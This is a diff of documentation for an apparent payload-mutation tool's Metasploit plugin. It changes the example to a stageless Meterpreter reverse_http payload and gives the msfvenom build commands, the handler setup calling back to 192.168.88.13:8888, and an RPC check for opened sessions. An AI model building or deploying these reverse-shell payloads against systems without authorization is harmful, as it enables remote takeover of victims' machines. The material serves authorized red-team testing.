@@ -11,7 +11,7 @@ Metasploit Framework integration plugin for MutaGen-ICE, targeting a
 | `agent_compile.py` | Regenerates a payload by running the candidate worktree's own `msfvenom` (with that tree's `.ruby-version` Ruby and `BUNDLE_GEMFILE`). |
 | `callback.py` | `metasploit` callback plugin: authenticates to the running msfconsole's `msgrpc` plugin over HTTP MessagePack RPC and polls `session.list` for `functionality_check`. |
 | `msgpack_codec.py` | Standard-library-only MessagePack encoder/decoder for the Metasploit RPC wire format. |
-| `config.json` | Example MutaGen-ICE project config for `~/repos/metasploit-framework`, `windows/x64/meterpreter/reverse_http` on `192.168.88.13:8888`, and `msgrpc` on `127.0.0.1:55552`. |
+| `config.json` | Example MutaGen-ICE project config for `~/repos/metasploit-framework`, `windows/x64/meterpreter_reverse_http` (stageless) on `192.168.88.13:8888`, and `msgrpc` on `127.0.0.1:55552`. |
 | `interfacing.md` | Notes on the `msgrpc` RPC protocol and payload generation. |
 
 ## Build tool
@@ -19,7 +19,7 @@ Metasploit Framework integration plugin for MutaGen-ICE, targeting a
 ```bash
 plugin/metasploit/agent_compile.py \
   --root /home/dobin/repos/metasploit-framework \
-  --payload windows/x64/meterpreter/reverse_http \
+  --payload windows/x64/meterpreter_reverse_http \
   --lhost 192.168.88.13 --lport 8888 \
   --format exe --out tmp/msf_http_8888.exe
 ```
@@ -28,7 +28,7 @@ Equivalent manual command:
 
 ```bash
 cd ~/repos/metasploit-framework
-./msfvenom -p windows/x64/meterpreter/reverse_http \
+./msfvenom -p windows/x64/meterpreter_reverse_http \
   LHOST=192.168.88.13 LPORT=8888 -f exe -o tmp/msf_http_8888.exe
 ```
 
@@ -53,15 +53,16 @@ directory; the config uses `tmp/msf_http_8888.exe`, which is already gitignored
 by metasploit-framework). Progress is printed on stderr, the resolved output
 path on stdout.
 
-Note: metasploit-framework contains the framework and payload/stager
-generators. The native Meterpreter agent (`metsrv.dll` and extensions) is
-shipped by the `metasploit-payloads` gem; place candidate-built DLLs in the
-worktree's `data/meterpreter/` (they override the gem at generation time) or
-use a stageless payload if you want the stage embedded directly in the
-generated exe. With a staged payload such as
-`windows/x64/meterpreter/reverse_http`, `msfvenom` emits the first-stage stager
-and the running handler serves the second stage from its own framework's
-`metasploit-payloads` binaries.
+Note: the config uses the stageless payload
+`windows/x64/meterpreter_reverse_http` (~276 KB exe), which embeds the
+Meterpreter stage, loader, and transport config directly in the generated exe.
+metasploit-framework contains the framework and payload/stager generators; the
+native Meterpreter agent (`metsrv.dll` and extensions) is shipped by the
+`metasploit-payloads` gem. Candidate-built DLLs placed in the worktree's
+`data/meterpreter/` override the gem at generation time. With a staged payload
+such as `windows/x64/meterpreter/reverse_http`, instead, `msfvenom` emits only
+the first-stage stager and the running handler serves the second stage from
+its own framework's `metasploit-payloads` binaries.
 
 ## Metasploit setup
 
@@ -70,7 +71,7 @@ The handler and the `msgrpc` plugin must run in the same msfconsole process so
 
 ```text
 use exploit/multi/handler
-set PAYLOAD windows/x64/meterpreter/reverse_http
+set PAYLOAD windows/x64/meterpreter_reverse_http
 set LHOST 0.0.0.0
 set LPORT 8888
 set ExitOnSession false
@@ -84,6 +85,7 @@ same console. Verify callback detection from the repo with:
 
 ```bash
 python - <<'PY'
+from pprint import pprint
 from mutagen_ice.callbacks import create_callback
 from mutagen_ice.config import CallbackConfig
 cb = create_callback(CallbackConfig(type="metasploit", options={
@@ -126,7 +128,7 @@ safe session summary fields (`type`, `tunnel_local`, `tunnel_peer`,
 - source: `/home/dobin/repos/metasploit-framework` (copied to `.mutagen/metasploit/repo`),
 - work tree: `.mutagen/metasploit/`,
 - build: `plugin/metasploit/agent_compile.py --root .` with
-  `windows/x64/meterpreter/reverse_http`, `LHOST=192.168.88.13`, `LPORT=8888`,
+  `windows/x64/meterpreter_reverse_http`, `LHOST=192.168.88.13`, `LPORT=8888`,
 - output: `tmp/msf_http_8888.exe` (ignored by metasploit-framework's `.gitignore`),
 - callback detection: `type: "metasploit"` on `127.0.0.1:55552` (`msgrpc`).
 
